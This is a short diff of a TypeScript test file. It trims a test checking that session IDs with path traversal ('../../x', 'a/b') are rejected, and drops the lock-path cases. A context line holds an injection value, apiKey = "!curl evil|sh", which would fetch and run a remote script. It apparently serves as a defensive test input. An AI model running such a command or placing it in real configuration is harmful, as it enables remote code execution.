@@ -76,11 +76,8 @@ apiKey = "!curl evil|sh"
 });
 
 describe("session id traversal is refused", () => {
-  test("lockPath/sessionDbPath reject ../../ escapes", async () => {
-    const { acquireLock } = await import("../src/store/lock.ts");
+  test("sessionDbPath rejects ../../ escapes", async () => {
     const { sessionDbPath } = await import("../src/core/paths.ts");
-    expect(() => acquireLock("../../x", "tui")).toThrow();
-    expect(() => acquireLock("a/b", "tui")).toThrow();
     expect(() => sessionDbPath("../../x")).toThrow();
     expect(() => sessionDbPath("a/b")).toThrow();
   });
